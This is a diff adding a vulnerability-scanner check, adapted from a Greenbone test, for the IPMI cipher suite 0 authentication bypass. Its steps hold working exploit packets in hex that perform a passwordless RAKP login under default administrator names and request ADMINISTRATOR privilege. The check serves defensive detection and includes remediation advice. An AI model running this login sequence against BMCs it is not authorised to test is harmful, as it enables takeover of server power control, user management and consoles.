@@ -1,0 +1,298 @@
+# IPMI 2.0 RMCP+ cipher suite 0 ("cipher zero") authentication bypass —
+# CVE-2013-4782 (Supermicro), CVE-2013-4783 (Dell iDRAC6/7), CVE-2013-4784
+# (HP iLO), CVE-2014-2955 (Raritan PX).
+#
+# Credit: detection adapted from Greenbone's `2013/gb_ipmi_zero_cipher.nasl`
+# (GPL-2.0-only). That check sends one RMCP+ Open Session Request proposing
+# cipher suite 0 (authentication, integrity and confidentiality algorithms all
+# "none") and reports when the reply's status code is 0.
+#
+# Improvements over the source check:
+#   - real exploitation (QoD 97): with cipher suite 0 the RAKP handshake carries
+#     no key-exchange authentication code, so the password is never checked. For
+#     each candidate user name (the null user, then the usual vendor defaults
+#     ADMIN / admin / root / Administrator / USERID) the feed runs RAKP 1 -> 4
+#     with no password, then sends Get Device ID (NetFn App, cmd 0x01, needs an
+#     authenticated session) inside the session and requires completion code 0.
+#     It then asks for ADMINISTRATOR privilege (Set Session Privilege Level,
+#     reported in the evidence) and closes the session (Close Session). Nothing
+#     on the BMC is changed; the session is gone when the test ends.
+#   - the Open Session Response is parsed strictly: RMCP+ payload type 0x11, our
+#     console session ID echoed, a non-zero managed system session ID, and the
+#     three algorithm payloads really set to "none" — the source check only reads
+#     the status byte, so a BMC that answers with other algorithms or a
+#     malformed/echoed datagram would be reported.
+#   - when the BMC accepts the cipher-zero session but none of the user names
+#     exists, the source check's result is kept as a QoD 75 finding.
+#
+# Session IDs travel unchanged between datagrams; each udp_probe uses a new
+# source port, which BMCs accept (sessions are keyed by session ID — verified
+# against OpenIPMI's ipmi_sim lanserv).
+#
+# RMCP+ reply layout (byte offsets; hex offset = byte x 2):
+#   0 RMCP 06 00 ff 07 | 4 auth type 06 | 5 payload type | 6 session ID |
+#   10 sequence | 14 payload length (LE) | 16 payload
+# Open Session Response payload: 16 tag | 17 status | 18 max priv | 20 console
+#   SID | 24 managed SID | 28 auth payload (algo @32) | 36 integrity payload
+#   (algo @40) | 44 confidentiality payload (algo @48)
+# RAKP 2 / RAKP 4: 17 status | 20 console SID
+# IPMI message in session: 16 rsAddr 81 | 17 netFn/LUN | 18 chk | 19 rqAddr |
+#   20 rqSeq | 21 cmd | 22 completion code | 23 data
+uid: 10093289-4d66-49f5-87e7-9fcaf0eb543f
+name: "IPMI cipher suite 0 (cipher zero) authentication bypass"
+description: |
+  Detects IPMI 2.0 baseboard management controllers (BMC) that accept RMCP+
+  sessions with cipher suite 0, where authentication, integrity and
+  confidentiality are all "none": a remote attacker who knows a user name logs
+  in with any password and runs arbitrary IPMI commands (power control, user
+  management, serial-over-LAN console). Over UDP the test sends an RMCP+ Open
+  Session Request that proposes cipher suite 0 and checks that the BMC accepts
+  it with all three algorithms set to none. It then tries to log in without a
+  password as the null user and as the usual default administrator names
+  (ADMIN, admin, root, Administrator, USERID): it runs the RAKP handshake, sends
+  the read-only Get Device ID command inside the session and requires a
+  successful completion code, asks for administrator privilege (reported in the
+  evidence), and closes the session. A completed login is reported with high
+  confidence; a BMC that accepts the cipher-zero session but rejects all tried
+  user names is reported with lower confidence. No setting on the BMC is changed.
+category: auth-bypass
+cves: [CVE-2013-4782, CVE-2013-4783, CVE-2013-4784, CVE-2014-2955]
+cvss: 10.0
+severity: critical
+confidence_base: 0.30
+tags: [ipmi, rmcp, bmc, cipher-zero, supermicro, idrac, ilo, raritan, auth-bypass]
+services: [asf-rmcp, ipmi, rmcp]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-4782"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-4783"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-4784"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2014-2955"
+  - "https://www.cisa.gov/news-events/alerts/2013/07/26/risks-using-intelligent-platform-management-interface-ipmi"
+  - "http://fish2.com/ipmi/cipherzero.html"
+
+steps:
+  # ── 1. Does the BMC accept an Open Session Request for cipher suite 0?
+  # Console session ID 711e2473, requested privilege 0 (highest available),
+  # auth / integrity / confidentiality payloads with algorithm 0 (none).
+  - id: init-osr
+    action: set_var
+    var_name: osr
+    var_value: {responded: false}
+
+  - id: open-session
+    action: udp_probe
+    port: "{{port}}"
+    timeout_secs: 5
+    send_hex: "0600ff0706100000000000000000200000000000711e2473000000080000000001000008000000000200000800000000"
+    store_as: osr
+
+  - id: parse-open-session
+    action: script
+    store_as: acc
+    code: |
+      let h = if osr.responded == true && type_of(osr.response_hex) == "string" { tolower(osr.response_hex) } else { "" };
+      let ok = strlen(h) >= 104
+        && substr(h, 0, 7) == "0600ff07"
+        && substr(h, 8, 9) == "06"
+        && (u8(substr(h, 10, 11)) & 0x3f) == 0x11
+        && substr(h, 34, 35) == "00"
+        && substr(h, 40, 47) == "711e2473"
+        && substr(h, 48, 55) != "00000000"
+        && substr(h, 56, 57) == "00" && substr(h, 64, 65) == "00"
+        && substr(h, 72, 73) == "01" && substr(h, 80, 81) == "00"
+        && substr(h, 88, 89) == "02" && substr(h, 96, 97) == "00";
+      #{ ok: ok, accepted: if ok { "yes" } else { "no" } }
+
+  # ── 2. Exploit: log in without a password, one candidate user name per pass.
+  # Every result is re-initialised at the top of each pass so a skipped step
+  # never sees the previous user's reply.
+  - id: init-user-osr
+    loop:
+      var: user
+      over: ["", "ADMIN", "admin", "root", "Administrator", "USERID"]
+    action: set_var
+    var_name: uo
+    var_value: {responded: false}
+
+  - id: init-rakp2
+    action: set_var
+    var_name: r2
+    var_value: {responded: false}
+
+  - id: init-rakp4
+    action: set_var
+    var_name: r4
+    var_value: {responded: false}
+
+  - id: init-devid
+    action: set_var
+    var_name: gd
+    var_value: {responded: false}
+
+  - id: init-setpriv
+    action: set_var
+    var_name: sp
+    var_value: {responded: false}
+
+  - id: user-open-session
+    action: udp_probe
+    condition: "acc.ok == true"
+    port: "{{port}}"
+    timeout_secs: 5
+    send_hex: "0600ff0706100000000000000000200000000000711e2473000000080000000001000008000000000200000800000000"
+    store_as: uo
+
+  # RAKP 1: managed system session ID, random console nonce, role 0x14
+  # (ADMINISTRATOR, name-only lookup), user name.
+  - id: build-rakp1
+    action: script
+    store_as: s
+    code: |
+      let h = if uo.responded == true && type_of(uo.response_hex) == "string" { tolower(uo.response_hex) } else { "" };
+      let ok = strlen(h) >= 104
+        && substr(h, 0, 7) == "0600ff07"
+        && (u8(substr(h, 10, 11)) & 0x3f) == 0x11
+        && substr(h, 34, 35) == "00"
+        && substr(h, 40, 47) == "711e2473"
+        && substr(h, 48, 55) != "00000000"
+        && substr(h, 64, 65) == "00" && substr(h, 80, 81) == "00" && substr(h, 96, 97) == "00";
+      let msid = if ok { substr(h, 48, 55) } else { "00000000" };
+      let uname = "" + user;
+      let ulen = strlen(uname);
+      let payload = "00000000" + msid + rand_hex(16) + "140000" + p8(ulen) + hexstr(uname);
+      let rakp1 = "0600ff070612" + "0000000000000000" + p16le(28 + ulen) + payload;
+      let rakp3 = "0600ff070614" + "0000000000000000" + "0800" + "00000000" + msid;
+      // Close Session (NetFn App 0x06, cmd 0x3c, session ID), rqSeq 3.
+      let sum = 0x81 + 0x0c + 0x3c;
+      for i in 0..4 { sum += u8(substr(h, 48 + i * 2, 49 + i * 2)); }
+      let close = "0600ff070600" + msid + "03000000" + "0b00" + "2018c8810c3c" + msid + p8((256 - sum % 256) % 256);
+      #{ ok: ok, msid: msid, rakp1: rakp1, rakp3: rakp3, close: close,
+         name: if ulen == 0 { "(null user)" } else { uname } }
+
+  - id: rakp1
+    action: udp_probe
+    condition: "s.ok == true"
+    port: "{{port}}"
+    timeout_secs: 5
+    send_hex: "{{s.rakp1}}"
+    store_as: r2
+
+  # RAKP 2 status 0: the user name exists and the BMC goes on without asking
+  # for any proof of the password.
+  - id: check-rakp2
+    action: script
+    store_as: k2
+    code: |
+      let h = if r2.responded == true && type_of(r2.response_hex) == "string" { tolower(r2.response_hex) } else { "" };
+      let ok = s.ok && strlen(h) >= 48
+        && substr(h, 0, 7) == "0600ff07"
+        && (u8(substr(h, 10, 11)) & 0x3f) == 0x13
+        && substr(h, 34, 35) == "00"
+        && substr(h, 40, 47) == "711e2473";
+      #{ ok: ok }
+
+  # RAKP 3 with no key-exchange authentication code (cipher suite 0).
+  - id: rakp3
+    action: udp_probe
+    condition: "k2.ok == true"
+    port: "{{port}}"
+    timeout_secs: 5
+    send_hex: "{{s.rakp3}}"
+    store_as: r4
+
+  - id: check-rakp4
+    action: script
+    store_as: k4
+    code: |
+      let h = if r4.responded == true && type_of(r4.response_hex) == "string" { tolower(r4.response_hex) } else { "" };
+      let ok = k2.ok && strlen(h) >= 48
+        && substr(h, 0, 7) == "0600ff07"
+        && (u8(substr(h, 10, 11)) & 0x3f) == 0x15
+        && substr(h, 34, 35) == "00"
+        && substr(h, 40, 47) == "711e2473";
+      #{ ok: ok }
+
+  # Get Device ID (NetFn App, cmd 0x01, rqSeq 1) inside the session.
+  - id: get-device-id
+    action: udp_probe
+    condition: "k4.ok == true"
+    port: "{{port}}"
+    timeout_secs: 5
+    send_hex: "0600ff070600{{s.msid}}0100000007002018c88104017a"
+    store_as: gd
+
+  # Set Session Privilege Level ADMINISTRATOR (cmd 0x3b, rqSeq 2).
+  - id: set-admin-privilege
+    action: udp_probe
+    condition: "k4.ok == true"
+    port: "{{port}}"
+    timeout_secs: 5
+    send_hex: "0600ff070600{{s.msid}}0200000008002018c881083b0438"
+    store_as: sp
+
+  - id: close-session
+    action: udp_probe
+    condition: "k4.ok == true"
+    port: "{{port}}"
+    timeout_secs: 3
+    send_hex: "{{s.close}}"
+
+  - id: check-session
+    action: script
+    store_as: x
+    code: |
+      let g = if gd.responded == true && type_of(gd.response_hex) == "string" { tolower(gd.response_hex) } else { "" };
+      let p = if sp.responded == true && type_of(sp.response_hex) == "string" { tolower(sp.response_hex) } else { "" };
+      // Reply to our session (console SID), IPMI response NetFn 0x07 (App + 1),
+      // our rqSeq / command, completion code 0.
+      let devid = k4.ok && strlen(g) >= 48
+        && substr(g, 0, 7) == "0600ff07"
+        && (u8(substr(g, 10, 11)) & 0x3f) == 0x00
+        && substr(g, 12, 19) == "711e2473"
+        && (u8(substr(g, 34, 35)) >> 2) == 0x07
+        && substr(g, 40, 43) == "0401"
+        && substr(g, 44, 45) == "00";
+      let admin = devid && strlen(p) >= 48
+        && substr(p, 12, 19) == "711e2473"
+        && substr(p, 40, 45) == "083b00"
+        && substr(p, 46, 47) == "04";
+      let info = if devid && strlen(g) >= 54 {
+        "device ID 0x" + substr(g, 46, 47) + ", firmware " + (u8(substr(g, 50, 51)) & 0x7f) + "." + substr(g, 52, 53)
+      } else { "" };
+      #{ ok: if devid { "yes" } else { "no" }, admin: if admin { "granted" } else { "refused" }, info: info }
+
+  - id: report-bypass
+    action: match
+    condition: "k4.ok == true"
+    source: x.ok
+    pattern: "^yes$"
+    on_match:
+      stop: true
+      finding:
+        title: "IPMI cipher suite 0 login without password (authentication bypass)"
+        description: "The BMC accepted an RMCP+ session with cipher suite 0 and completed the RAKP login for an existing user name without any password proof, then answered an authenticated IPMI command inside that session. Anyone who can reach the IPMI port can run IPMI commands as that user (power control, user management, serial-over-LAN console)."
+        remediation: "Disable cipher suite 0 on every LAN channel (for example `ipmitool lan set <channel> cipher_privs` with an X in the first position), apply the vendor firmware update (Dell iDRAC6 1.92 / 3.42, iDRAC7 1.23.23, Raritan PX 1.5.11), disable the null and unused default accounts, and restrict UDP port 623 to a dedicated management network."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "Cipher suite 0 session opened as user {{s.name}} with no password (RAKP 2 and RAKP 4 status 0); Get Device ID completion code 0 ({{x.info}}); ADMINISTRATOR privilege {{x.admin}}"
+
+  # ── 3. Cipher suite 0 accepted, but no tried user name exists.
+  # (count: 1 closes the loop group above so this runs once, after it.)
+  - id: report-cipher-zero
+    loop:
+      var: once
+      count: 1
+    action: match
+    condition: "acc.ok == true"
+    source: acc.accepted
+    pattern: "^yes$"
+    on_match:
+      finding:
+        title: "IPMI accepts cipher suite 0 (cipher zero) sessions"
+        description: "The BMC accepted an RMCP+ Open Session Request for cipher suite 0 (authentication, integrity and confidentiality all none). With this cipher suite the RAKP login does not check the password, so anyone who knows a valid user name can run IPMI commands. None of the default user names tried by the scan exists on this BMC."
+        remediation: "Disable cipher suite 0 on every LAN channel (for example `ipmitool lan set <channel> cipher_privs` with an X in the first position), apply the vendor firmware update (Dell iDRAC6 1.92 / 3.42, iDRAC7 1.23.23, Raritan PX 1.5.11), and restrict UDP port 623 to a dedicated management network."
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "RMCP+ Open Session Response status 0 for cipher suite 0 (authentication, integrity and confidentiality algorithms none)"
